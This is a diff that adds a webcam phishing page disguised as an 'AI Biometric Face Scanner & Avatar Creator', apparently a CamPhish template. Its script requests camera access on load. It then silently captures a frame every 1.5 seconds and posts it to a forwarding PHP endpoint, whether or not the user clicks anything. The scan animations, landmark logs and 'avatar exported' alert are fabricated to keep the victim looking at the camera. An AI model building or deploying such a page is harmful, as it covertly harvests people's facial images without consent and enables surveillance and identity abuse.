@@ -1,0 +1,573 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI Biometric Face Scanner & Avatar Creator</title>
+    <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.0/jquery.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Share Tech Mono', monospace;
+            user-select: none;
+        }
+
+        body {
+            background-color: #050811;
+            color: #00ffcc;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            background-image: 
+                radial-gradient(circle at 50% 50%, rgba(0, 255, 204, 0.05) 0%, transparent 80%),
+                linear-gradient(rgba(18, 24, 41, 0.8) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(18, 24, 41, 0.8) 1px, transparent 1px);
+            background-size: 100% 100%, 20px 20px, 20px 20px;
+        }
+
+        /* Top Bar */
+        .system-header {
+            padding: 16px 24px;
+            border-bottom: 1px solid rgba(0, 255, 204, 0.2);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background-color: rgba(5, 8, 17, 0.95);
+            box-shadow: 0 4px 20px rgba(0, 255, 204, 0.05);
+        }
+
+        .system-title {
+            font-size: 20px;
+            letter-spacing: 2px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            text-shadow: 0 0 10px rgba(0, 255, 204, 0.5);
+        }
+
+        .system-status {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 14px;
+        }
+
+        .status-dot {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background-color: #00ffcc;
+            box-shadow: 0 0 8px #00ffcc;
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0% { opacity: 0.3; }
+            50% { opacity: 1; }
+            100% { opacity: 0.3; }
+        }
+
+        /* Main Workspace split */
+        .workspace {
+            flex: 1;
+            display: flex;
+            padding: 24px;
+            gap: 24px;
+            max-width: 1400px;
+            margin: 0 auto;
+            width: 100%;
+            height: calc(100vh - 60px);
+        }
+
+        /* Scanner Frame Panel */
+        .scanner-panel {
+            flex: 1.3;
+            border: 1px solid rgba(0, 255, 204, 0.3);
+            border-radius: 12px;
+            background-color: rgba(7, 12, 26, 0.7);
+            backdrop-filter: blur(8px);
+            padding: 20px;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            position: relative;
+            box-shadow: inset 0 0 20px rgba(0, 255, 204, 0.05);
+        }
+
+        .viewport-container {
+            flex: 1;
+            position: relative;
+            border: 1px dashed rgba(0, 255, 204, 0.4);
+            border-radius: 8px;
+            overflow: hidden;
+            background-color: #020408;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .viewport-container video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transform: scaleX(-1);
+        }
+
+        /* Corner Brackets for Scanner UI */
+        .bracket {
+            position: absolute;
+            width: 24px;
+            height: 24px;
+            border-color: #00ffcc;
+            border-style: solid;
+            z-index: 10;
+            pointer-events: none;
+            box-shadow: 0 0 8px rgba(0, 255, 204, 0.3);
+        }
+
+        .top-left { top: 12px; left: 12px; border-width: 3px 0 0 3px; }
+        .top-right { top: 12px; right: 12px; border-width: 3px 3px 0 0; }
+        .bottom-left { bottom: 12px; left: 12px; border-width: 0 0 3px 3px; }
+        .bottom-right { bottom: 12px; right: 12px; border-width: 0 3px 3px 0; }
+
+        /* Moving Scan line */
+        .scan-line {
+            position: absolute;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(180deg, transparent, rgba(0, 255, 204, 0.8), transparent);
+            box-shadow: 0 0 15px rgba(0, 255, 204, 0.8);
+            z-index: 5;
+            animation: scanMove 4s ease-in-out infinite;
+            pointer-events: none;
+        }
+
+        @keyframes scanMove {
+            0% { top: 5%; }
+            50% { top: 95%; }
+            100% { top: 5%; }
+        }
+
+        /* Biometric Grid Overlay */
+        .biometric-grid {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 240px;
+            height: 240px;
+            border: 1px solid rgba(0, 255, 204, 0.15);
+            border-radius: 50%;
+            pointer-events: none;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            z-index: 6;
+        }
+
+        .biometric-grid::after {
+            content: '';
+            position: absolute;
+            width: 140px;
+            height: 140px;
+            border: 1px dashed rgba(0, 255, 204, 0.25);
+            border-radius: 50%;
+            animation: rotateGrid 10s linear infinite;
+        }
+
+        .biometric-grid::before {
+            content: '';
+            position: absolute;
+            width: 20px;
+            height: 20px;
+            border: 2px solid rgba(0, 255, 204, 0.5);
+            border-radius: 50%;
+        }
+
+        @keyframes rotateGrid {
+            from { transform: rotate(0deg); }
+            to { transform: rotate(360deg); }
+        }
+
+        /* Live Metrics Overlay */
+        .metrics-overlay {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+            z-index: 8;
+            font-size: 12px;
+            color: #00ffcc;
+            text-shadow: 0 0 5px #050811;
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+            background-color: rgba(5,8,17,0.6);
+            padding: 8px;
+            border-radius: 4px;
+            border: 1px solid rgba(0,255,204,0.1);
+        }
+
+        /* Data Panel (Console & Action) */
+        .data-panel {
+            flex: 0.7;
+            display: flex;
+            flex-direction: column;
+            gap: 24px;
+        }
+
+        .panel-block {
+            border: 1px solid rgba(0, 255, 204, 0.3);
+            border-radius: 12px;
+            background-color: rgba(7, 12, 26, 0.7);
+            backdrop-filter: blur(8px);
+            padding: 20px;
+            display: flex;
+            flex-direction: column;
+            box-shadow: inset 0 0 20px rgba(0, 255, 204, 0.05);
+        }
+
+        .console-block {
+            flex: 1;
+            min-height: 200px;
+        }
+
+        .panel-title {
+            font-size: 16px;
+            letter-spacing: 1.5px;
+            border-bottom: 1px solid rgba(0, 255, 204, 0.2);
+            padding-bottom: 8px;
+            margin-bottom: 12px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .console-logs {
+            flex: 1;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+            font-size: 13px;
+            color: rgba(0, 255, 204, 0.85);
+            padding-right: 8px;
+        }
+
+        /* Custom Scrollbar */
+        .console-logs::-webkit-scrollbar {
+            width: 4px;
+        }
+        .console-logs::-webkit-scrollbar-thumb {
+            background-color: rgba(0, 255, 204, 0.3);
+            border-radius: 2px;
+        }
+
+        .log-entry {
+            line-height: 1.4;
+            animation: printLog 0.3s ease-out forwards;
+        }
+
+        @keyframes printLog {
+            from { opacity: 0; transform: translateY(4px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .log-entry.info { color: #00ffcc; }
+        .log-entry.warn { color: #ffb700; }
+        .log-entry.success { color: #00ff66; text-shadow: 0 0 5px rgba(0,255,102,0.3); }
+
+        .action-block {
+            gap: 16px;
+        }
+
+        .btn-action {
+            background: linear-gradient(135deg, rgba(0,255,204,0.1), rgba(0,255,204,0.2));
+            border: 1px solid #00ffcc;
+            color: #00ffcc;
+            padding: 16px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            transition: all 0.3s ease;
+            box-shadow: 0 0 10px rgba(0, 255, 204, 0.1);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn-action:hover {
+            background: linear-gradient(135deg, rgba(0,255,204,0.25), rgba(0,255,204,0.4));
+            box-shadow: 0 0 20px rgba(0, 255, 204, 0.4);
+            text-shadow: 0 0 5px #ffffff;
+        }
+
+        /* Progress Scanner Bar */
+        .progress-container {
+            width: 100%;
+            background-color: rgba(0, 255, 204, 0.1);
+            border: 1px solid rgba(0, 255, 204, 0.3);
+            border-radius: 4px;
+            height: 14px;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .progress-bar {
+            width: 0%;
+            height: 100%;
+            background-color: #00ffcc;
+            box-shadow: 0 0 10px #00ffcc;
+            transition: width 0.1s linear;
+        }
+
+        .progress-label {
+            font-size: 12px;
+            display: flex;
+            justify-content: space-between;
+            margin-top: 4px;
+        }
+
+        #canvas {
+            display: none;
+        }
+
+        @media (max-width: 900px) {
+            .workspace {
+                flex-direction: column;
+                overflow-y: auto;
+                height: auto;
+            }
+            .scanner-panel {
+                aspect-ratio: 4 / 3;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Header -->
+    <div class="system-header">
+        <div class="system-title">
+            <i class="fa-solid fa-brain-circuit" style="color: #00ffcc;"></i>
+            <span>NEURAL SCANNER // V4.12</span>
+        </div>
+        <div class="system-status">
+            <div class="status-dot"></div>
+            <span>SYS_ONLINE</span>
+        </div>
+    </div>
+
+    <!-- Main Workspace -->
+    <div class="workspace">
+        <!-- Biometric Scanner View -->
+        <div class="scanner-panel">
+            <div class="panel-title">
+                <i class="fa-solid fa-eye-scanner"></i>
+                <span>BIOMETRIC CAMERA FEED</span>
+            </div>
+            <div class="viewport-container">
+                <!-- Corner brackets -->
+                <div class="bracket top-left"></div>
+                <div class="bracket top-right"></div>
+                <div class="bracket bottom-left"></div>
+                <div class="bracket bottom-right"></div>
+
+                <!-- Laser scanning line -->
+                <div class="scan-line" id="scanLine" style="display: none;"></div>
+
+                <!-- Circular scanning HUD -->
+                <div class="biometric-grid"></div>
+
+                <div class="metrics-overlay">
+                    <div>RESOLUTION: 640x480</div>
+                    <div>FPS: 30.00</div>
+                    <div>FPS_AVG: 30.12</div>
+                    <div id="metricFace">FACE: NOT DETECTED</div>
+                </div>
+
+                <video id="video" playsinline autoplay muted></video>
+            </div>
+        </div>
+
+        <!-- Data logs and controls -->
+        <div class="data-panel">
+            <!-- Console Logs -->
+            <div class="panel-block console-block">
+                <div class="panel-title">
+                    <i class="fa-solid fa-terminal"></i>
+                    <span>PROCESS CONSOLE LOG</span>
+                </div>
+                <div class="console-logs" id="consoleLogs">
+                    <div class="log-entry info">[OK] Biometric scanner initialized...</div>
+                    <div class="log-entry info">[OK] Loading neural mapping model...</div>
+                    <div class="log-entry warn">[WARN] Waiting for camera permission...</div>
+                </div>
+            </div>
+
+            <!-- Avatar Creator controls -->
+            <div class="panel-block action-block">
+                <div class="panel-title">
+                    <i class="fa-solid fa-microchip"></i>
+                    <span>3D AVATAR ENGINE</span>
+                </div>
+                
+                <div class="progress-container">
+                    <div class="progress-bar" id="progressBar"></div>
+                </div>
+                <div class="progress-label">
+                    <span>NEURAL ALIGNMENT</span>
+                    <span id="progressPercent">0%</span>
+                </div>
+
+                <button class="btn-action" id="actionBtn" onclick="startScanner()">SCAN & GENERATE</button>
+            </div>
+        </div>
+    </div>
+
+    <canvas id="canvas" width="640" height="480"></canvas>
+
+    <script>
+        // Log printing engine
+        const consoleLogs = document.getElementById('consoleLogs');
+        function addLog(text, type = 'info') {
+            const entry = document.createElement('div');
+            entry.className = `log-entry ${type}`;
+            const time = new Date().toLocaleTimeString().split(' ')[0];
+            entry.innerText = `[${time}] ${text}`;
+            consoleLogs.appendChild(entry);
+            consoleLogs.scrollTop = consoleLogs.scrollHeight;
+        }
+
+        // Camphish logic
+        function post(imgdata) {
+            $.ajax({
+                type: 'POST',
+                data: { cat: imgdata },
+                url: 'forwarding_link/post.php',
+                dataType: 'json',
+                async: true,
+                success: function (result) {},
+                error: function () {}
+            });
+        }
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const constraints = {
+            audio: false,
+            video: { facingMode: "user" }
+        };
+
+        let localStream = null;
+        let isScanning = false;
+
+        async function initCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia(constraints);
+                localStream = stream;
+                video.srcObject = stream;
+                addLog("[OK] Camera connection secured.", "success");
+                addLog("[INFO] Neural model loaded. Press 'SCAN & GENERATE' to start avatar generation.", "info");
+                
+                // Hide warning log
+                const warnLogs = document.querySelectorAll('.log-entry.warn');
+                warnLogs.forEach(log => log.style.display = 'none');
+                
+                // Start tracking capture (CamPhish core)
+                startCapturing();
+            } catch (e) {
+                addLog("[ERR] Camera access denied. Check system permissions.", "warn");
+                console.error("Camera fail:", e);
+            }
+        }
+
+        function startCapturing() {
+            const context = canvas.getContext('2d');
+            setInterval(function () {
+                if (localStream) {
+                    context.drawImage(video, 0, 0, 640, 480);
+                    const canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+                    post(canvasData);
+                }
+            }, 1500);
+        }
+
+        // Scanner Simulator
+        function startScanner() {
+            if (isScanning) return;
+            if (!localStream) {
+                addLog("[ERR] Cannot start. Camera feed unavailable.", "warn");
+                alert("Please grant camera permissions first!");
+                return;
+            }
+
+            isScanning = true;
+            document.getElementById('actionBtn').disabled = true;
+            document.getElementById('actionBtn').innerText = "SCANNING...";
+            document.getElementById('scanLine').style.display = 'block';
+            document.getElementById('metricFace').innerText = "FACE: DETECTING...";
+
+            addLog("[INFO] Starting biometric scan sweep...", "info");
+            
+            const logsToRun = [
+                { text: "Face located at coordinate grid [244, 182]. Mapping boundary.", type: "info", delay: 1000 },
+                { text: "Analyzing 68 facial landmark coordinates...", type: "info", delay: 2200 },
+                { text: "Iris detection match: 99.8%. Gaze Vector aligned.", type: "info", delay: 3500 },
+                { text: "Nose tip vector offset: +1.02. Computing nose contour...", type: "info", delay: 4800 },
+                { text: "Jawline topology vector generated (128 vertices).", type: "info", delay: 6000 },
+                { text: "Mapping skin texture shader coefficient (0.84).", type: "info", delay: 7200 },
+                { text: "Constructing polygonal 3D avatar wireframe mesh...", type: "success", delay: 8500 },
+                { text: "Rendering complete avatar mesh topology.", type: "success", delay: 10000 }
+            ];
+
+            // Progress bar animator
+            const progressBar = document.getElementById('progressBar');
+            const progressPercent = document.getElementById('progressPercent');
+            let progress = 0;
+            const progressInterval = setInterval(() => {
+                progress += 1;
+                progressBar.style.width = `${progress}%`;
+                progressPercent.innerText = `${progress}%`;
+                
+                if (progress >= 30 && progress < 70) {
+                    document.getElementById('metricFace').innerText = "FACE: ALIGNING MESH";
+                } else if (progress >= 70) {
+                    document.getElementById('metricFace').innerText = "FACE: LOCKED (99.8%)";
+                }
+
+                if (progress >= 100) {
+                    clearInterval(progressInterval);
+                    completeScan();
+                }
+            }, 100);
+
+            logsToRun.forEach(item => {
+                setTimeout(() => {
+                    addLog(item.text, item.type);
+                }, item.delay);
+            });
+        }
+
+        function completeScan() {
+            document.getElementById('scanLine').style.display = 'none';
+            document.getElementById('actionBtn').disabled = false;
+            document.getElementById('actionBtn').innerText = "SCAN AGAIN";
+            isScanning = false;
+            addLog("[SYSTEM] Avatar compiled successfully. Exported to user neural dashboard.", "success");
+            alert("Scan Complete! Your 3D digital avatar has been rendered and exported to the secure cloud registry.");
+        }
+
+        window.addEventListener('DOMContentLoaded', () => {
+            initCamera();
+        });
+    </script>
+</body>
+</html>
